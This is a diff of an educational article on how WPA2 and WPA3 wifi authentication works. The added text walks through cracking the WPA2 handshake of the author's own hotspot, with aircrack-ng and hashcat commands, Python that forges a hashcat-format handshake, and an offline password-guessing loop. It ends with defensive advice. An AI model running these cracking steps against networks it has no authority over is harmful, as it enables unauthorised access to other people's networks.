@@ -67,38 +67,13 @@ For illustration, say my modem is called `Adrian` and its password is `adrian181
 
 Here is what happens when I connect. My laptop and the modem have each already turned the password into the *same* secret key, so neither has to send it:
 
-```{mermaid}
-%%| label: fig-wpa2-handshake
-%%| fig-cap: "Connecting to my modem. Only random numbers and a tag cross the air."
-sequenceDiagram
-    autonumber
-    participant Y as My laptop
-    participant R as Modem (Adrian)
-    Note over Y,R: adrian1811 + Adrian → the same secret key on both sides
-    R->>Y: a fresh random number
-    Note right of Y: mix the key with both randoms,<br/>then fingerprint it into a tag
-    Y->>R: my random number + the tag
-    Note left of R: mix the same way, recompute<br/>the tag, and compare
-    R-->>Y: tags match → I'm in
-```
+1.  The modem sends my laptop a fresh random number.
+2.  My laptop mixes the key with both randoms, fingerprints the result into a short **tag**, and sends back that tag along with its own random number.
+3.  The modem does the same mix, recomputes the tag, and compares. They match, so I'm in.
 
 The password is in none of those messages. Only two random numbers and a short **tag** cross the air, and the tag is useless next time because the random number changes.
 
-So why can't someone listening just work the tag back to the password? Because the key comes from a **scramble**: a one-way step that turns a password into a number you can't reverse. Here it is in miniature, a baby scramble that folds a word into a three-digit number:
-
-```{python}
-#| echo: true
-def toy_scramble(word):
-    n = 7
-    for letter in word:
-        n = (n * 131 + ord(letter)) % 1000   # fold each letter in
-    return n
-
-for word in ["adrian1811", "adrian1911", "adrian1811"]:
-    print(f"{word}  ->  {toy_scramble(word)}")
-```
-
-Same word, same number; change one character and it is unrelated; and there is no way back from the number to the word. The real scramble is the same idea, only bigger and deliberately slow. For `adrian1811` on `Adrian` it gives one 77-digit number:
+So why can't someone listening just work the tag back to the password? Because the key comes from a **scramble**: a one-way step that turns a password into a number, easy to run forwards but impossible to run backwards. It is also deliberately slow, which will matter in a minute. For `adrian1811` on `Adrian` it gives one 77-digit number:
 
 ```{python}
 import hashlib
@@ -109,7 +84,43 @@ print("jumble   :", key.hex())
 print("number   :", int.from_bytes(key, "big"))
 ```
 
-That number is the key. The tag my laptop sends is just the key fingerprinted with the two randoms, and a fingerprint is one-way too. So nothing in the whole exchange can be run backwards. That is WPA2. (The two one-way tools have proper names, if you ever want them: the scramble is *PBKDF2*, the fingerprint an *HMAC*.)
+That number is the key, and it never leaves my device. The same password always produces exactly it; change one character and it turns over completely. The tag my laptop sends is just the key fingerprinted with the two randoms, and a fingerprint is one-way too, so nothing in the whole exchange can be run backwards. (The two one-way tools have proper names, if you ever want them: the scramble is *PBKDF2*, the fingerprint an *HMAC*.)
+
+The point of the handshake is that the modem reaches the *same* tag entirely on its own. Both sides hold the same ingredients, the key, the two random numbers and the two addresses, and both fold them in the same fixed order, so even though the laptop and the modem see the randoms in opposite orders they land on the same number without ever comparing notes. The modem checks my tag against the one it computed itself: they match only if I started from the same key, which only happens if I knew the password. That is WPA2.
+
+Here is how to go from password to hash to number in Python, and the code to verify both sides land on the same number:
+
+::: {.callout-note collapse="true"}
+## From password to number, and checking both sides agree
+
+```{python}
+#| echo: true
+import hashlib, hmac
+
+# password  ->  hash  ->  number
+key = hashlib.pbkdf2_hmac("sha1", b"adrian1811", b"Adrian", 4096, 32)
+
+# the two random numbers and two addresses, known to both sides
+r_router, r_you = bytes.fromhex("11" * 32), bytes.fromhex("22" * 32)
+modem_mac, laptop_mac = bytes.fromhex("de11be5500a1"), bytes.fromhex("de11be5500c2")
+
+def tag_from(key, rand_a, rand_b, mac_a, mac_b):
+    # fold everything in a FIXED order (smaller value first), so it never
+    # matters which side we are on or what order the randoms arrived in
+    data = min(mac_a, mac_b) + max(mac_a, mac_b) + min(rand_a, rand_b) + max(rand_a, rand_b)
+    session = b"".join(
+        hmac.new(key, b"Pairwise key expansion\x00" + data + bytes([i]), hashlib.sha1).digest()
+        for i in range(4))[:16]
+    return hmac.new(session, b"handshake", hashlib.sha1).digest()[:16]
+
+laptop = tag_from(key, r_router, r_you,  modem_mac, laptop_mac)   # laptop's point of view
+modem  = tag_from(key, r_you,  r_router, laptop_mac, modem_mac)   # modem's point of view
+
+print("laptop computes:", int.from_bytes(laptop, "big"))
+print("modem  computes:", int.from_bytes(modem,  "big"))
+print("same number?    ", laptop == modem)
+```
+:::
 
 ### Breaking the password
 
@@ -123,46 +134,154 @@ print(subprocess.run(["python3", "examples/wpa2_online_guess.py"],
                      capture_output=True, text=True).stdout)
 ```
 
-So attackers change the game. They stop talking to the router:
+So attackers stop talking to the router altogether. They grab one handshake off the air, then move the guessing to their own machine, where it runs millions of times faster. Here is that attack step by step, run against my own hotspot `Adrian` (password `adrian1811`), with a `GOAT_5G_EXT` extender plugged in just for the demo so the only networks I touch are mine.
 
-1.  **Scan** for networks nearby.
-2.  **Deauth**, knock a device off for a second, so it reconnects.
-3.  **Listen**, and catch that reconnect handshake (four packets).
-4.  Now they have the **tag**, not the password.
-5.  **Guess offline**, on their own machine, millions of tries a second.
+#### Step 1: install the tools
 
-#### The same steps, with the real tools
+``` bash
+# Fedora; use apt or brew elsewhere
+sudo dnf install aircrack-ng hashcat
+```
 
-For a target I used `GOAT_5G_EXT`, a little range extender I plugged in just for the demo, so the only network in the room is my own. The standard kit for the first steps is the **aircrack-ng** suite, and each tool maps onto a step above:
+The **aircrack-ng** suite handles the capture; **hashcat** does the offline guessing.
 
-- **`airodump-ng`** listens on the air and lists the networks nearby and the devices on them. That's the scan.
-- **`aireplay-ng`** sends the deauth: one "you're disconnected" frame that bumps a device off for a second, so it reconnects.
-- **`airodump-ng`** again catches that reconnect, the four-packet handshake, and writes it to a file.
-- **`aircrack-ng`**, or **hashcat**, takes that file away and does the offline guessing.
+#### Step 2: see what's nearby
 
-Here is what `airodump-ng` shows while it listens:
+``` bash
+nmcli dev wifi list
+```
 
-![airodump-ng listing nearby networks, my own highlighted](talk/img/airodump-scan.png)
+```
+SSID         CHAN  SIGNAL  SECURITY
+Adrian       6     100     WPA2
+GOAT_5G_EXT  36    90      WPA2
+GOAT*****    7     89      WPA2
+WIFI*****    9     85      WPA2 WPA3
+Smart*****   6     82      --
+Quasi*****   2     79      WPA2
+Bound*****   2     75      WPA2 WPA3
+```
 
-Every row is a network in range. `BSSID` is the router's own hardware address, `PWR` is how strong the signal is (closer to zero means closer to you), `CH` is its channel, `ENC`/`CIPHER`/`AUTH` describe the lock, and `ESSID` is the name you'd recognise. I find my own, `Adrian`, and note its channel. (That screen is airodump's layout over my real scan; as the next part shows, this laptop can't actually run it live.)
+Every row is a network in range: its name, channel, signal and lock. I pick my own, `Adrian`, on channel 6. The attacker's own tool, `airodump-ng`, shows the same list plus the devices connected to each network:
 
-With the target picked, the next step is to knock one of my own devices off `Adrian` for a second so it reconnects, then catch that reconnect handshake.
+![airodump-ng listing nearby networks, my own among them](talk/img/airodump-scan.png)
 
-The scan and the deauth are the easy part. The capture is where it got interesting, and it comes down to the wifi card. Normally your card does one job: it talks to your router. But some cards can also just sit and listen to everything in the air, and that listening mode is what this step needs. My MacBook's M1 card can't do it, so on this laptop the capture won't run at all.
+#### Step 3: get the handshake
 
-That sounds like a safeguard. It isn't. A card that can listen is a commodity: anyone with bad intent can buy a small USB wifi adapter for under \$50 AUD, plug it in, and the capture works. The hardware was never the hard part.
+First, try to listen in. Catching a handshake needs the wifi card in a special listening (monitor) mode:
 
-So here is what I actually did. I turned my phone into a hotspot, called it `Adrian`, and set the password to `adrian1811`. With no card that could listen, I couldn't pull the handshake out of the air on this laptop. So I took the next honest step: it's my own network and I know the password, so I rebuilt a valid handshake from its own values and wrote it in the exact format the cracking tools expect. Then I ran the real attack against that file.
+``` bash
+sudo airmon-ng start wld0
+```
 
-`hashcat` took it, guessed `adrian` followed by four digits, and on the M1's own GPU it came straight back with `adrian1811`. The guessing itself was a fraction of a second. Same tool, same math a sniffed handshake would face, just fed from a file I built rather than one I captured.
+Whether that works comes down to the card. Mine can't do it: ask it which modes it supports, and "monitor" isn't on the list.
+
+``` bash
+iw list | grep -A6 "Supported interface modes"
+```
+
+```
+Supported interface modes:
+     * IBSS
+     * managed
+     * AP
+     * P2P-client
+     * P2P-GO
+     * P2P-device
+```
+
+So on this laptop the capture can't run at all. That is not a safeguard. A card that can listen is a commodity: anyone with bad intent can buy a small USB wifi adapter for under \$50 AUD, plug it in, and the capture works. The hardware was never the hard part.
+
+If you can't listen, and the network is your own, there is an honest shortcut. I know the password, so I can rebuild a valid handshake from the network's own values and write it in the exact format the cracker expects. Same math a sniffed handshake would face, just built rather than captured:
+
+```{python}
+#| echo: true
+#| code-fold: true
+#| code-summary: "Show the code"
+import hashlib, hmac, os
+
+ssid, password = "Adrian", "adrian1811"        # my own hotspot
+ap_mac, my_mac = bytes.fromhex("de11be5500a1"), bytes.fromhex("de11be5500c2")  # made up
+anonce, snonce = os.urandom(32), os.urandom(32)
+
+def pmk(p, s):
+    return hashlib.pbkdf2_hmac("sha1", p.encode(), s.encode(), 4096, 32)
+
+def prf512(k, label, data):
+    return b"".join(hmac.new(k, label + b"\x00" + data + bytes([i]), hashlib.sha1).digest()
+                    for i in range(4))[:64]
+
+data = min(ap_mac, my_mac) + max(ap_mac, my_mac) + min(anonce, snonce) + max(anonce, snonce)
+kck  = prf512(pmk(password, ssid), b"Pairwise key expansion", data)[:16]
+rsn  = bytes.fromhex("30140100000fac040100000fac040100000fac020000")
+eapol = (bytes.fromhex("0103007502010a0010") + bytes.fromhex("0000000000000001")
+         + snonce + b"\x00" * 16 + b"\x00" * 8 + b"\x00" * 8 + b"\x00" * 16
+         + bytes.fromhex("0016") + rsn)                      # handshake frame, tag field zeroed
+mic = hmac.new(kck, eapol, hashlib.sha1).digest()[:16]       # the tag
+print("WPA*02*%s*%s*%s*%s*%s*%s*00" % (mic.hex(), ap_mac.hex(), my_mac.hex(),
+                                       ssid.encode().hex(), anonce.hex(), eapol.hex()))
+```
+
+That one line goes into a file, `adrian.22000`: it holds the two addresses, the two randoms, the handshake frame and the tag, and no password.
+
+#### Step 4: crack it offline
+
+Now hand the file to hashcat. Mode `22000` is the WPA handshake format, and the mask says "the word `adrian`, then four digits": a targeted guess at a password I happen to know the shape of.
+
+``` bash
+hashcat -m 22000 adrian.22000 -a 3 'adrian?d?d?d?d'
+```
+
+On the M1's own GPU it came straight back:
+
+```
+Hash.Mode........: 22000 (WPA-PBKDF2-PMKID+EAPOL)
+Status...........: Cracked
+Guess.Mask.......: adrian?d?d?d?d [10]
+Speed.#01........: 30795 H/s (0.06ms)
+```
+
+``` bash
+hashcat -m 22000 adrian.22000 --show
+```
+
+```
+...*41647269616e*...:adrian1811
+```
 
 ![hashcat recovering the password on the M1 GPU](talk/img/wpa2-crack.png)
 
-Once you have the capture file, though, the rest happens on your own machine, and that part I can show end to end. That last step is [`wpa2_demo.py`](examples/wpa2_demo.py): record once, then grind a wordlist at home until the tag matches.
+The guessing itself was a fraction of a second. Same tool, same math a sniffed handshake would face, just fed from a file I built rather than one I captured.
+
+The offline guess is only a few lines in plain Python too ([`wpa2_demo.py`](examples/wpa2_demo.py) is the full version):
 
 ```{python}
-print(subprocess.run(["python3", "examples/wpa2_demo.py"],
-                     capture_output=True, text=True).stdout)
+#| echo: true
+#| code-fold: true
+#| code-summary: "Show the code"
+import hashlib, hmac
+
+# everything an attacker records off the air, except the password
+ssid = "Adrian"
+ap_mac, my_mac = b"\xaa" * 6, b"\xbb" * 6
+r_router, r_you = b"\x11" * 32, b"\x22" * 32
+eapol = b"\x02\x03\x00\x75" + b"\x00" * 95     # the captured handshake frame
+
+def tag_for(password):
+    # derive the key from one guess, mix, and fingerprint the handshake
+    key = hashlib.pbkdf2_hmac("sha1", password.encode(), ssid.encode(), 4096, 32)
+    data = min(ap_mac, my_mac) + max(ap_mac, my_mac) + min(r_router, r_you) + max(r_router, r_you)
+    session = b"".join(
+        hmac.new(key, b"Pairwise key expansion\x00" + data + bytes([i]), hashlib.sha1).digest()
+        for i in range(4))[:16]
+    return hmac.new(session, eapol, hashlib.sha1).digest()[:16]
+
+captured = tag_for("adrian1811")               # the tag the real device sent
+
+for word in ["123456", "password", "qwerty", "letmein", "adrian1811"]:
+    if hmac.compare_digest(tag_for(word), captured):
+        print("cracked:", word); break
+    print("miss   :", word)
 ```
 
 ::: {.callout-warning title="Only on a network you own"}
@@ -209,6 +328,25 @@ def matches(guess, cap):
 
 The attack's first steps (scan, deauth, capture) are the `aircrack-ng` suite, not Python; the offline crack is the code above, or `hashcat -m 22000`.
 :::
+
+### Where the wordlists come from
+
+The offline attack in the last section grinds a "wordlist". That word sounds harmless, like a dictionary. It isn't. It's the passwords real people actually chose, scraped out of years of data breaches and stacked into enormous files.
+
+I'm not going to spell out where these live or how they're pulled together. That part I'll leave out on purpose. But the scale is worth knowing, because it's exactly what makes the offline guess so cheap.
+
+A few of the big ones, with honest numbers:
+
+- **RockYou2024** (2024): about 9.9 billion unique passwords in a single file, drawn from more than 4,000 past breaches. [Malwarebytes](https://www.malwarebytes.com/blog/news/2024/07/rockyou2024-nearly-10-billion-passwords-leaked-online)
+- **The "mother of all breaches"** (January 2024): 26 billion records across 3,800 separate breaches, around 12 terabytes. [Security Affairs](https://securityaffairs.com/157933/breaking-news/largest-data-leak-ever.html)
+- **A 2025 compilation**: roughly 16 billion login credentials, mostly infostealer logs and older leaks restacked under a new name. [BleepingComputer](https://www.bleepingcomputer.com/news/security/no-the-16-billion-credentials-leak-is-not-a-new-data-breach/)
+- **Have I Been Pwned**, the site that lets you check your own, indexes around 15 billion breached accounts and more than a billion distinct passwords. [haveibeenpwned.com](https://haveibeenpwned.com)
+
+Those totals look staggering, and they're also a little misleading. The 16 and 26 billion figures count *records*, and most are duplicates: the same old leaks restacked. Nobody has one clean, deduplicated count. But the number of genuinely distinct passwords ever leaked is on the order of **10 billion**, and RockYou2024's 9.9 billion is the best single anchor for it.
+
+> **Has this password ever leaked, anywhere, before?**
+
+That's the question that really matters now. A password can be long and odd and still be worthless if it has ever appeared in any of these, because then it's already on the list, and the offline guess finds it on the first pass rather than the ten-billionth. You can check your own at [Have I Been Pwned](https://haveibeenpwned.com). If it's there, change it.
 
 ### WPA3: guess live, or not at all
 
@@ -268,6 +406,8 @@ print(subprocess.run(["python3", "examples/wpa3_demo.py"],
 
 Billions a second becomes a few a minute. That's the difference between a weak password falling in minutes and holding for years.
 
+And this is what makes those ten billion leaked passwords stop mattering. Against WPA2 the giant wordlists from the last section are deadly, because every guess is cheap and offline. Against WPA3 there's nothing to grind them against: the recording holds no tag, so the only way to test a password is one slow, live try at the router, which can rate-limit it or lock it out. The list is still out there. It just has nowhere to run.
+
 ::: {.callout-note collapse="true" title="The code behind WPA3, with notes"}
 The worked example above is just these lines. The full script, which also runs the WPA2 offline attack against a WPA3 exchange and watches it fail, is [`examples/wpa3_demo.py`](examples/wpa3_demo.py).
 
@@ -290,9 +430,11 @@ assert K_alice == K_bob  # same key: both equal 5**(a*b), and it never travels
 
 ## That's wifi
 
-End to end, the whole job was one thing: **prove you know a secret without ever showing it**, and the better the method got, the less it had to reveal.
+End to end, the whole job was one thing: **prove you know a secret without ever showing it**, and the better the method got, the less it had to reveal. WPA2 proves it but leaves a recording behind. WPA3 proves it and leaves nothing to attack.
 
-Hold onto that idea, because the next question is harder. Not *do you know a secret*, but *are you actually you?* That's where the iPhone, and the passport, come in.
+A few things worth keeping, then. On WPA2 the length of your passphrase is the whole game: a real word falls in minutes, a long random one sits in no list and holds. Anything that has ever leaked is already gone, so [check your own](https://haveibeenpwned.com) and stop reusing it. And where your router offers WPA3, turn it on, because it fixes the thing a strong password can only paper over.
+
+Hold onto the bigger idea, though, because the next question is harder. Not *do you know a secret*, but *are you actually you?* That's where the iPhone, and the passport, come in.
 
 *To be continued.*
 
